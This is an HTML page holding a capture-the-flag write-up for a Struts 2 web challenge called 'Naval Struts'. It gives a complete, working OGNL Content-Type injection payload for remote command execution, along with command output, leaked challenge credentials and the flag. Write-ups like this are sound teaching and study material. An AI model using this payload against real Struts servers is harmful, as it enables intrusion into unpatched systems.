@@ -1,0 +1,506 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Naval Struts &middot; ASEAN StarQuest CTF 2026 write-up</title>
+<meta name="description" content="Naval Struts write-up: ASEAN StarQuest CTF 2026 ([ASEAN] Web, 100 PTS). A Struts 2 archival portal leaks a temporary Basic-auth account, but the real bug is OGNL injection through the Content-Type header on an .action endpoint, giving Tomcat RCE and /app/flag.txt.">
+<link rel="icon" href="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCA2NCA2NCI+CiAgPHJlY3Qgd2lkdGg9IjY0IiBoZWlnaHQ9IjY0IiByeD0iMTQiIGZpbGw9IiMwYTEwMWMiLz4KICA8Y2lyY2xlIGN4PSIzMiIgY3k9IjMyIiByPSIyMiIgZmlsbD0ibm9uZSIgc3Ryb2tlPSIjYzlmMjVjIiBzdHJva2Utb3BhY2l0eT0iLjQ1IiBzdHJva2Utd2lkdGg9IjMiIHN0cm9rZS1kYXNoYXJyYXk9IjMgNyIgc3Ryb2tlLWxpbmVjYXA9InJvdW5kIi8+CiAgPHBhdGggZD0iTTMyIDcgTDM3LjYgMjYuNCBMNTcgMzIgTDM3LjYgMzcuNiBMMzIgNTcgTDI2LjQgMzcuNiBMNyAzMiBMMjYuNCAyNi40IFoiIGZpbGw9IiNjOWYyNWMiLz4KICA8Y2lyY2xlIGN4PSIzMiIgY3k9IjMyIiByPSI0LjYiIGZpbGw9IiMwYTEwMWMiLz4KICA8Y2lyY2xlIGN4PSIzMiIgY3k9IjMyIiByPSIxLjkiIGZpbGw9IiNjOWYyNWMiLz4KPC9zdmc+Cg==" type="image/svg+xml">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@500;600;700&amp;family=IBM+Plex+Sans:ital,wght@0,400;0,500;0,600;1,400&amp;family=JetBrains+Mono:wght@400;500;600;700&amp;display=swap" rel="stylesheet">
+<meta name="theme-color" content="#0a101c">
+<style>
+/* ASEAN StarQuest CTF 2026 write-ups — "mission console" theme.
+   deep navy ground, one lime signal, squared display face, hairline rules.
+   every colour is a token; nothing is decorative glow. */
+
+:root {
+  --bg: #0a101c;
+  --bg-2: #0f1728;
+  --bg-3: #141e33;
+  --term: #060a12;
+  --term-2: #0e1524;
+  --ink: #eef1f6;
+  --ink-2: #c9d1de;
+  --muted: #93a0b4;
+  --line: #1c2740;
+  --line-2: #2c3a57;
+  --accent: #c9f25c;
+  --accent-ink: #0a101c;
+  --accent-soft: rgba(201, 242, 92, .12);
+  --sans: "IBM Plex Sans", system-ui, -apple-system, "Segoe UI", sans-serif;
+  --disp: "Chakra Petch", "IBM Plex Sans", system-ui, sans-serif;
+  --mono: "JetBrains Mono", ui-monospace, "Cascadia Mono", Consolas, monospace;
+  --r: 6px;
+}
+
+* { box-sizing: border-box; }
+html { scroll-behavior: smooth; }
+body {
+  margin: 0;
+  background: var(--bg);
+  color: var(--ink);
+  font: 400 17px/1.68 var(--sans);
+  -webkit-font-smoothing: antialiased;
+  -moz-osx-font-smoothing: grayscale;
+  text-rendering: optimizeLegibility;
+}
+a { color: var(--accent); text-underline-offset: 3px; text-decoration-thickness: 1px; }
+::selection { background: var(--accent); color: var(--accent-ink); }
+img { max-width: 100%; }
+
+/* ---------- top bar ---------- */
+.top {
+  position: sticky; top: 0; z-index: 30;
+  background: rgba(10, 16, 28, .9);
+  backdrop-filter: blur(10px);
+  border-bottom: 1px solid var(--line);
+}
+.top .wrap {
+  max-width: 1080px; margin: 0 auto; padding: 13px 24px;
+  display: flex; align-items: center; gap: 26px;
+}
+.brand { display: flex; align-items: center; gap: 11px; text-decoration: none; color: var(--ink); flex: none; }
+.brand .mark {
+  display: grid; place-items: center; width: 34px; height: 34px;
+  border: 1px solid var(--line-2); border-radius: var(--r); background: var(--bg-2);
+}
+.brand .mark svg { display: block; width: 24px; height: 24px; }
+.brand .bt { display: flex; flex-direction: column; line-height: 1.2; }
+.brand b { font: 700 15.5px var(--disp); letter-spacing: .01em; }
+.brand small {
+  font: 500 11.5px var(--mono); letter-spacing: .08em; text-transform: uppercase; color: var(--muted);
+}
+.top nav { margin-left: auto; display: flex; align-items: center; gap: 20px; overflow-x: auto; scrollbar-width: none; }
+.top nav::-webkit-scrollbar { display: none; }
+.top nav a {
+  font: 500 11.5px var(--mono); letter-spacing: .1em; text-transform: uppercase;
+  color: var(--muted); text-decoration: none; white-space: nowrap;
+  padding: 6px 0; border-bottom: 1px solid transparent;
+}
+.top nav a:hover { color: var(--accent); border-bottom-color: var(--accent); }
+
+/* ---------- page frame ---------- */
+.wrap-page { max-width: 1080px; margin: 0 auto; padding: 30px 24px 88px; }
+.crumb {
+  display: flex; flex-wrap: wrap; align-items: center; gap: 8px;
+  font: 500 11.5px var(--mono); letter-spacing: .06em; text-transform: uppercase;
+  color: var(--muted); margin: 2px 0 24px;
+}
+.crumb a { color: var(--muted); text-decoration: none; }
+.crumb a:hover { color: var(--accent); }
+.crumb span { color: var(--line-2); }
+.crumb b { color: var(--ink-2); font-weight: 500; }
+
+.crumb, .page-head, .toc, article, .pager, .foot { max-width: 720px; margin-left: auto; margin-right: auto; }
+
+.page-head { padding-top: 24px; border-top: 1px solid var(--line); }
+.page-head h1, .hero h1 {
+  font: 700 clamp(36px, 5.4vw, 56px)/1.02 var(--disp); letter-spacing: -.01em;
+  margin: 0 0 14px; color: var(--ink); text-wrap: balance;
+}
+.pills { display: flex; flex-wrap: wrap; align-items: baseline; gap: 0; margin: 0 0 22px; }
+.pill {
+  font: 500 11.5px var(--mono); letter-spacing: .1em; text-transform: uppercase;
+  color: var(--muted); background: none; border: 0; padding: 0; border-radius: 0;
+}
+.pill + .pill::before { content: "/"; margin: 0 10px; color: var(--line-2); }
+.pill-cat { color: var(--accent); }
+.byline { margin: 0 0 22px; font: 400 15px var(--mono); color: var(--muted); }
+.byline b { color: var(--accent); font-weight: 600; }
+
+.meta-grid {
+  display: grid; grid-template-columns: repeat(5, minmax(0, 1fr)); margin: 0;
+  border-top: 1px solid var(--line); border-bottom: 1px solid var(--line);
+}
+.meta-grid div { padding: 13px 14px 13px 0; }
+.meta-grid div + div { padding-left: 14px; border-left: 1px solid var(--line); }
+.meta-grid dt {
+  font: 500 11px var(--mono); letter-spacing: .1em; text-transform: uppercase;
+  color: var(--muted); margin-bottom: 5px;
+}
+.meta-grid dd { margin: 0; font: 600 14px var(--disp); color: var(--ink); letter-spacing: .01em; word-break: break-word; }
+
+/* ---------- steps nav ---------- */
+.toc { margin-top: 26px; padding: 18px 0 8px; border-bottom: 1px solid var(--line); }
+.toc b {
+  display: block; margin-bottom: 10px;
+  font: 500 11.5px var(--mono); letter-spacing: .14em; text-transform: uppercase; color: var(--muted);
+}
+.toc ol {
+  list-style: none; margin: 0; padding: 0;
+  display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 0 34px;
+}
+.toc li { margin: 0; }
+.toc a {
+  display: flex; align-items: baseline; gap: 12px; padding: 6px 0;
+  text-decoration: none; color: var(--ink-2);
+  font: 400 15px/1.4 var(--sans);
+}
+.toc a:hover { color: var(--accent); }
+.toc i { flex: none; font: 500 11.5px var(--mono); font-style: normal; color: var(--accent); letter-spacing: .04em; }
+
+/* ---------- article ---------- */
+article { margin-top: 6px; }
+article p { margin: 0 0 20px; max-width: 60ch; text-wrap: pretty; }
+article h2 {
+  scroll-margin-top: 88px;
+  margin: 66px 0 20px; padding-top: 20px; border-top: 1px solid var(--line);
+  font: 600 27px/1.15 var(--disp); letter-spacing: 0; color: var(--ink); text-wrap: balance;
+}
+article h3 {
+  margin: 34px 0 10px; font: 500 11.5px var(--mono); letter-spacing: .12em;
+  text-transform: uppercase; color: var(--accent);
+}
+article ul, article ol { margin: 0 0 20px; padding-left: 20px; max-width: 60ch; }
+article li { margin: 8px 0; }
+article li::marker { color: var(--accent); font-family: var(--mono); }
+article blockquote {
+  margin: 24px 0; padding: 16px 20px; max-width: 60ch;
+  background: var(--bg-2); border-top: 1px solid var(--line); border-bottom: 1px solid var(--line);
+  color: var(--ink-2);
+}
+article blockquote p { margin: 0; }
+article code {
+  font: 500 .86em var(--mono); background: var(--bg-3); border: 1px solid var(--line);
+  border-radius: 3px; padding: 1px 5px; color: #e7eefb; word-break: break-word;
+}
+article hr { border: 0; border-top: 1px solid var(--line); margin: 46px 0; }
+article strong { font-weight: 600; color: var(--ink); }
+article table {
+  width: 100%; border-collapse: collapse; margin: 28px 0;
+  font: 400 13px/1.5 var(--mono);
+}
+article th {
+  text-align: left; font: 500 11px var(--mono); letter-spacing: .1em; text-transform: uppercase;
+  color: var(--muted); padding: 0 14px 10px 0; border-bottom: 1px solid var(--line-2);
+}
+article td { padding: 10px 14px 10px 0; border-bottom: 1px solid var(--line); vertical-align: top; color: var(--ink-2); }
+article td code { font-size: 12.5px; background: transparent; border: 0; padding: 0; white-space: nowrap; color: var(--ink); }
+
+.mathbox {
+  margin: 28px 0; padding: 18px 20px; text-align: center;
+  background: var(--bg-2); border-top: 1px solid var(--line); border-bottom: 1px solid var(--line);
+  font: 500 14px/2 var(--mono); color: var(--ink);
+}
+.mathbox code { background: transparent; border: 0; padding: 0; font-size: 14px; }
+
+/* wide blocks break out of the 720px text column on wide screens, never past the viewport */
+article figure, article table, .mathbox, pre.console, pre.python, pre.json {
+  margin-left: calc(50% - min(440px, 50vw - 24px));
+  margin-right: calc(50% - min(440px, 50vw - 24px));
+}
+
+/* ---------- kali / python blocks ---------- */
+pre.console, pre.python, pre.json {
+  position: relative; margin-top: 28px; margin-bottom: 28px;
+  background: var(--term); color: #d7deea;
+  border: 1px solid var(--line); border-radius: var(--r); overflow: hidden; text-align: left;
+}
+pre.console::before, pre.python::before, pre.json::before {
+  content: attr(data-label); display: block; padding: 10px 16px;
+  background: var(--term-2); border-bottom: 1px solid var(--line);
+  font: 500 11.5px var(--mono); letter-spacing: .1em; text-transform: uppercase; color: var(--ink-2);
+}
+pre.console::before { color: var(--accent); }
+pre.console code, pre.python code, pre.json code {
+  display: block; padding: 16px 18px; overflow-x: auto;
+  font: 400 13.5px/1.6 var(--mono); color: inherit; background: none; border: 0;
+  border-radius: 0; white-space: pre-wrap; overflow-wrap: anywhere; tab-size: 4;
+}
+
+/* ---------- figures ---------- */
+figure { margin-top: 30px; margin-bottom: 30px; }
+figure img {
+  display: block; width: 100%; height: auto; border-radius: var(--r);
+  border: 1px solid var(--line-2); background: var(--term);
+}
+figure.artifact img { width: auto; max-width: 100%; margin: 0 auto; }
+figure.portrait img { width: auto; max-width: 340px; margin: 0 auto; }
+figcaption { margin-top: 10px; max-width: 78ch; font: 400 12.5px/1.55 var(--mono); color: var(--muted); text-wrap: pretty; }
+figcaption::before { content: "fig. "; color: var(--accent); font-weight: 500; }
+
+/* ---------- spoiler ---------- */
+.spoiler {
+  margin: 26px 0; padding: 20px; display: flex; flex-direction: column; align-items: flex-start; gap: 14px;
+  background: var(--bg-2); border: 1px solid var(--line-2); border-radius: var(--r);
+}
+.spoiler-btn {
+  appearance: none; border: 1px solid var(--accent); cursor: pointer;
+  font: 600 11.5px var(--mono); letter-spacing: .12em; text-transform: uppercase;
+  padding: 10px 16px; border-radius: 4px; background: var(--accent); color: var(--accent-ink);
+}
+.spoiler-btn:hover { background: transparent; color: var(--accent); }
+.spoiler-flag {
+  margin: 0; font: 600 16px/1.5 var(--mono); color: var(--accent); background: var(--term);
+  border: 1px solid var(--line); border-radius: 4px; padding: 12px 14px;
+  filter: blur(7px); user-select: none; transition: filter .2s ease; word-break: break-all;
+}
+.spoiler.revealed .spoiler-flag { filter: none; user-select: text; }
+.spoiler.revealed .spoiler-btn { display: none; }
+
+/* ---------- pager + footer ---------- */
+.pager {
+  display: grid; grid-template-columns: 1fr 1fr; margin-top: 68px;
+  border-top: 1px solid var(--line); border-bottom: 1px solid var(--line);
+}
+.pager a {
+  display: block; padding: 18px 22px 18px 0; text-decoration: none;
+  color: var(--ink); font: 600 20px/1.2 var(--disp); letter-spacing: .01em;
+}
+.pager a + a { border-left: 1px solid var(--line); padding-left: 22px; padding-right: 0; }
+.pager a span {
+  display: block; margin-bottom: 6px; font: 500 11.5px var(--mono);
+  letter-spacing: .12em; text-transform: uppercase; color: var(--muted);
+}
+.pager a:hover, .pager a:hover span { color: var(--accent); }
+.pager .nx { text-align: right; }
+.foot {
+  display: flex; flex-wrap: wrap; justify-content: space-between; gap: 8px;
+  margin-top: 56px; padding-top: 18px; border-top: 1px solid var(--line);
+  font: 500 12px var(--mono); letter-spacing: .04em; color: var(--muted);
+}
+.foot a { color: var(--muted); text-decoration: none; }
+.foot a:hover { color: var(--accent); }
+
+/* ---------- index ---------- */
+.hero {
+  display: grid; grid-template-columns: minmax(0, 1.2fr) minmax(0, .8fr); gap: 56px;
+  align-items: start; padding: 26px 0 12px;
+}
+.hero h1 { font-size: clamp(44px, 6.6vw, 82px); margin-bottom: 22px; }
+.hero h1 span { color: var(--accent); }
+.deck { max-width: 54ch; margin: 0 0 22px; font: 400 18.5px/1.62 var(--sans); color: var(--ink-2); text-wrap: pretty; }
+.poster { margin: 0; }
+.poster img { display: block; width: 100%; height: auto; border: 1px solid var(--line-2); border-radius: var(--r); }
+.poster figcaption { margin-top: 10px; max-width: 78ch; font: 400 12.5px/1.55 var(--mono); color: var(--muted); text-wrap: pretty; }
+.poster figcaption::before { content: ""; }
+
+.stats {
+  display: grid; grid-template-columns: repeat(4, minmax(0, 1fr));
+  margin: 28px 0 0; border-top: 1px solid var(--line); border-bottom: 1px solid var(--line);
+}
+.stats div { padding: 16px 16px 16px 0; }
+.stats div + div { padding-left: 16px; border-left: 1px solid var(--line); }
+.stats b { display: block; font: 700 36px/1 var(--disp); color: var(--ink); }
+.stats span {
+  display: block; margin-top: 7px; font: 500 11.5px var(--mono);
+  letter-spacing: .1em; text-transform: uppercase; color: var(--muted);
+}
+
+.sec {
+  display: flex; align-items: baseline; gap: 16px;
+  margin: 76px 0 12px; font: 600 30px/1.15 var(--disp); letter-spacing: 0; color: var(--ink);
+}
+.sec::after { content: ""; flex: 1; height: 1px; background: var(--line); align-self: center; }
+.sec .cnt {
+  font: 500 11.5px var(--mono); letter-spacing: .1em; text-transform: uppercase;
+  color: var(--accent); background: none; border: 0; padding: 0; border-radius: 0; white-space: nowrap;
+}
+.cat-note { margin: 0 0 18px; font: 400 16px/1.6 var(--sans); color: var(--muted); max-width: 60ch; text-wrap: pretty; }
+.cards { list-style: none; margin: 0; padding: 0; display: flex; flex-direction: column; }
+.card { border-top: 1px solid var(--line); }
+.card:last-child { border-bottom: 1px solid var(--line); }
+.card a {
+  display: grid; grid-template-columns: 3.2ch 68px minmax(0, 1fr) 2ch; align-items: start; gap: 0 20px;
+  padding: 16px 4px; text-decoration: none; color: var(--ink); transition: background .15s;
+}
+.card a:hover { background: var(--bg-2); }
+.card .no { font: 500 12.5px var(--mono); color: var(--accent); padding-top: 6px; }
+.card .thumb {
+  display: block; width: 68px; height: 51px; object-fit: cover; object-position: left top;
+  border: 1px solid var(--line-2); border-radius: 4px; background: var(--term);
+}
+.card .body { display: block; min-width: 0; }
+.card .row { display: flex; flex-wrap: wrap; align-items: baseline; gap: 0; margin-bottom: 6px; }
+.card .ttl { font: 600 21px/1.2 var(--disp); letter-spacing: .005em; margin-right: 16px; }
+.card a:hover .ttl { color: var(--accent); }
+.card .blurb { display: block; font: 400 15.5px/1.58 var(--sans); color: var(--ink-2); max-width: 68ch; text-wrap: pretty; }
+.card .go { font: 500 16px var(--mono); color: var(--muted); text-align: right; padding-top: 4px; }
+.card a:hover .go { color: var(--accent); }
+
+@media (max-width: 900px) {
+  .hero { grid-template-columns: 1fr; gap: 30px; }
+  .poster { max-width: 340px; }
+  .top nav a:not(:first-child):not(:last-child) { display: none; }
+}
+
+@media (max-width: 720px) {
+  .top .wrap { padding: 11px 16px; gap: 14px; }
+  .brand small { display: none; }
+  .wrap-page { padding: 22px 16px 64px; }
+  .meta-grid { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+  .meta-grid div { border-bottom: 1px solid var(--line); }
+  .meta-grid div:nth-child(odd) { border-left: 0; padding-left: 0; }
+  .meta-grid div:nth-child(even) { padding-left: 14px; }
+  .toc ol { grid-template-columns: 1fr; }
+  .stats { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+  .stats div { border-bottom: 1px solid var(--line); }
+  .stats div:nth-child(odd) { border-left: 0; padding-left: 0; }
+  .pager { grid-template-columns: 1fr; }
+  .pager a { padding-right: 0; }
+  .pager a + a { border-left: 0; border-top: 1px solid var(--line); padding-left: 0; }
+  .pager .nx { text-align: left; }
+  .card a { grid-template-columns: 3ch minmax(0, 1fr) 2ch; gap: 0 14px; }
+  .card .thumb { display: none; }
+  article table { display: block; overflow-x: auto; }
+  pre.console code, pre.python code, pre.json code { font-size: 12.5px; }
+  .sec { font-size: 25px; flex-wrap: wrap; }
+}
+</style>
+</head>
+<body>
+<header class="top"><div class="wrap">
+  <a class="brand" href="../index.html"><span class="mark" aria-hidden="true"><svg viewBox="0 0 64 64" fill="none"><circle cx="32" cy="32" r="22" stroke="#c9f25c" stroke-opacity=".45" stroke-width="3" stroke-dasharray="3 7" stroke-linecap="round"/><path d="M32 7 L37.6 26.4 L57 32 L37.6 37.6 L32 57 L26.4 37.6 L7 32 L26.4 26.4 Z" fill="#c9f25c"/><circle cx="32" cy="32" r="4.6" fill="#0a101c"/><circle cx="32" cy="32" r="1.9" fill="#c9f25c"/></svg></span><span class="bt"><b>ASEAN StarQuest CTF</b><small>2026 &middot; write-ups</small></span></a>
+  <nav>
+    <a href="../index.html">Index</a>
+    <a href="../index.html#cryptography">Cryptography</a>
+    <a href="../index.html#steganography">Steganography</a>
+    <a href="../index.html#forensics">Forensics</a>
+    <a href="../index.html#mobile">Mobile</a>
+    <a href="../index.html#reversing">Reverse Engineering</a>
+    <a href="https://zhameer.tampugao.workers.dev/writeups" rel="noopener">more write-ups &nearr;</a>
+  </nav>
+</div></header>
+
+<main class="wrap-page">
+  <nav class="crumb" aria-label="breadcrumb"><a href="../index.html">ASEAN StarQuest CTF 2026</a><span>/</span><a href="../index.html#web">[ASEAN] Web</a><span>/</span><b>Naval Struts</b></nav>
+
+  <header class="page-head">
+    <h1>Naval Struts</h1>
+    <div class="pills"><span class="pill-cat">[ASEAN] Web</span><span class="pill">100 PTS</span></div>
+    <dl class="meta-grid">
+      <div><dt>Player</dt><dd>zham</dd></div>
+      <div><dt>Category</dt><dd>[ASEAN] Web</dd></div>
+      <div><dt>Reward</dt><dd>100 PTS</dd></div>
+      <div><dt>Flag format</dt><dd>AJCCBC{...}</dd></div>
+      <div><dt>Target</dt><dd>http://3.1.224.56:10090/</dd></div>
+    </dl>
+  </header>
+
+  <nav class="toc" aria-label="Steps">
+    <b>Steps</b>
+    <ol>
+      <li><a href="#step-1"><i>01</i>Challenge Overview</a></li>
+      <li><a href="#step-2"><i>02</i>Initial Recon</a></li>
+      <li><a href="#step-3"><i>03</i>The Officer Portal Leak</a></li>
+      <li><a href="#step-4"><i>04</i>The Struts 2 Entry Point</a></li>
+      <li><a href="#step-5"><i>05</i>Reading the Flag</a></li>
+      <li><a href="#step-6"><i>06</i>Flag</a></li>
+      <li><a href="#step-7"><i>07</i>Lessons Learned</a></li>
+      <li><a href="#step-8"><i>08</i>References</a></li>
+    </ol>
+  </nav>
+
+  <article>
+
+<h2 id="step-1"><span>Challenge Overview</span></h2>
+<p><strong>Naval Struts</strong> is a web challenge served at <code>http://3.1.224.56:10090/</code>. The landing page is a &ldquo;Naval Archival Repository&rdquo; dashboard with a sidebar linking to a document registry, an export manifest, a catalog-status JSON file and an officer portal. The server is a Java/Tomcat application built on Apache Struts 2, and the goal is to read the flag from the host.</p>
+<p><code>100 PTS</code> &middot; <code>[ASEAN] Web</code> &middot; flag format <code>AJCCBC{...}</code></p>
+
+<h2 id="step-2"><span>Initial Recon</span></h2>
+<p>The dashboard is mostly a shell around three interesting endpoints: <code>/api/v1/catalog-status.json</code>, <code>/archive/search.action</code> and <code>/portal/officer/</code>. Fetching the JSON gives the catalog state and a pointer to a &ldquo;sealed&rdquo; record index that wants a clearance header:</p>
+<pre class="json" data-label="catalog-status.json"><code>GET /api/v1/catalog-status.json HTTP/1.1
+Host: 3.1.224.56:10090
+
+HTTP/1.1 200 OK
+{&quot;catalog&quot;:&quot;naval-archives&quot;,&quot;sealed_index&quot;:&quot;/api/v1/records/sealed&quot;,&quot;required_header&quot;:&quot;X-Clearance-Level&quot;}</code></pre>
+<p>The sealed endpoint returns a base64 blob for any value of <code>X-Clearance-Level</code>, but it is redacted — a nice-looking dead end. The <code>.action</code> suffix on the registry and export routes is the real tell: this is a Struts 2 application.</p>
+
+<h2 id="step-3"><span>The Officer Portal Leak</span></h2>
+<p><code>/portal/officer/</code> answers <code>401</code> with a <code>WWW-Authenticate: Basic realm="Officer Portal"</code> challenge. The 401 body itself leaks a temporary account:</p>
+<pre class="console" data-label="officer portal"><code>GET /portal/officer/ HTTP/1.1
+Host: 3.1.224.56:10090
+
+HTTP/1.1 401 Unauthorized
+WWW-Authenticate: Basic realm=&quot;Officer Portal&quot;
+
+# page body leaks:
+#   duty_officer_temp : InterimAcc3ss!2026
+
+GET /portal/officer/ HTTP/1.1
+Authorization: Basic ZHV0eV9vZmZpY2VyX3RlbXA6SW50ZXJpbUFjYzNzcyEyMDI2
+
+HTTP/1.1 200 OK
+ACCESS GRANTED
+Clearance: PENDING APPROVAL
+Records assigned: 0</code></pre>
+<p>The account authenticates but is still pending approval — clearance is a dead end, not a flag. It does confirm the app trusts client-side identity, which is a hint about the underlying framework rather than the data.</p>
+
+<h2 id="step-4"><span>The Struts 2 Entry Point</span></h2>
+<p>Struts 2 exposes <code>.action</code> endpoints that parse request headers with OGNL. The classic Content-Type OGNL payload (the S2-045 / Jakarta multipart parser family) lets an attacker execute arbitrary OGNL before the action runs. The app&rsquo;s own debrief calls the bug <strong>CVE-2013-2251 / S2-016</strong>, and the exploit is the same idea: put an OGNL expression in the <code>Content-Type</code> header of a request to any <code>.action</code> URL and have it run a command.</p>
+<p>A small Python helper sends the payload to <code>/archive/search.action</code> and prints the command output. The important part of the payload is the standard OGNL sandbox escape followed by a <code>ProcessBuilder</code> call:</p>
+<pre class="python" data-label="s2045.py"><code>payload = (
+  &quot;%{(#_=&#x27;multipart/form-data&#x27;).&quot;
+  &quot;(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).&quot;
+  &quot;(#_memberAccess?(#_memberAccess=#dm):((#container=#context[&#x27;com.opensymphony.xwork2.ActionContext.container&#x27;]).&quot;
+  &quot;(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).&quot;
+  &quot;(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).&quot;
+  &quot;(#context.setMemberAccess(#dm)))).(#cmd=&#x27;id&#x27;).&quot;
+  &quot;(#iswin=(@java.lang.System@getProperty(&#x27;os.name&#x27;).toLowerCase().contains(&#x27;win&#x27;))).&quot;
+  &quot;(#cmds=(#iswin?{&#x27;cmd.exe&#x27;,&#x27;/c&#x27;,#cmd}:{&#x27;/bin/sh&#x27;,&#x27;-c&#x27;,#cmd})).&quot;
+  &quot;(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).&quot;
+  &quot;(#process=#p.start()).&quot;
+  &quot;(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).&quot;
+  &quot;(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}&quot;
+)
+# sent as the Content-Type header of a GET to /archive/search.action</code></pre>
+<p>Running <code>id</code> returns a Tomcat worker:</p>
+<pre class="console" data-label="command execution"><code>$ python s2045.py &#x27;id&#x27;
+uid=1001(tomcat) gid=1001(tomcat) groups=1001(tomcat)</code></pre>
+
+<h2 id="step-5"><span>Reading the Flag</span></h2>
+<p>With command execution as <code>tomcat</code>, the flag is a file in the application directory. The challenge&rsquo;s own security debrief is sitting next to it and confirms the intended bug:</p>
+<pre class="console" data-label="/app"><code>$ python s2045.py &#x27;cat /app/flag.txt&#x27;
+[SECURITY DEBRIEF]
+CVE-2013-2251 (Apache Struts 2 S2-016 OGNL Execution)
+...
+AJCCBC{struts2_s2_016_d3cl4ss1f13d_0gnl_rce_v4ult_X6zk4CUjS9c2kt2q}
+
+$ python s2045.py &#x27;ls -la /app&#x27;
+README_legacy_backup.txt
+fleet_records_2012.zip
+legacy_tomcat_users.xml.bak
+nginx.conf
+flag.txt
+.flag.txt.bak</code></pre>
+
+<h2 id="step-6"><span>Flag</span></h2>
+<div class="spoiler">
+  <button class="spoiler-btn" type="button">click to reveal the flag</button>
+  <code class="spoiler-flag">AJCCBC{struts2_s2_016_d3cl4ss1f13d_0gnl_rce_v4ult_X6zk4CUjS9c2kt2q}</code>
+</div>
+
+<h2 id="step-7"><span>Lessons Learned</span></h2>
+<ul>
+<li><strong>Version banners and suffixes matter.</strong> <code>.action</code> URLs plus a Tomcat error page are enough to identify Struts 2; from there the OGNL injection surface is well documented.</li>
+<li><strong>Don&rsquo;t stop at the first leak.</strong> The officer portal credentials were a deliberate distraction: they authenticated but returned <code>PENDING APPROVAL</code>. The real path was code execution, not data access.</li>
+<li><strong>Redacted records are not the flag.</strong> The sealed-record endpoint happily returned base64 for any clearance value, but the payload was redacted. A response that looks like progress can still be a decoy.</li>
+<li><strong>Defenders:</strong> patch Struts 2, block OGNL-looking <code>Content-Type</code> headers at the WAF, and never let a 401 body disclose temporary credentials.</li>
+</ul>
+
+<h2 id="step-8"><span>References</span></h2>
+<ul>
+<li>Apache Struts 2 S2-016 / CVE-2013-2251 &mdash; OGNL expression injection via request parameters and headers.</li>
+<li>Apache Struts 2 S2-045 / CVE-2017-5638 &mdash; Content-Type OGNL injection in the Jakarta multipart parser.</li>
+<li>Exploit-DB / Packet Storm write-ups for the <code>ProcessBuilder</code> OGNL payload used above.</li>
+</ul>
+
+  </article>
+
+  <nav class="pager"><a href="../index.html"><span>&larr; all web write-ups</span>ASEAN StarQuest Web</a><a class="nx" href="iron-monsta-ftp.html"><span>next &rarr;</span>Iron Monsta FTP</a></nav>
+  <footer class="foot">
+    <span>ASEAN StarQuest CTF 2026 &middot; Naval Struts &middot; 100 PTS</span>
+    <span><a href="../index.html">all challenges</a></span>
+  </footer>
+</main>
+<script>
+(function(){
+  document.querySelectorAll('.spoiler-btn').forEach(function(b){
+    b.addEventListener('click', function(){ b.parentElement.classList.add('revealed'); });
+  });
+})();
+</script>
+</body>
+</html>
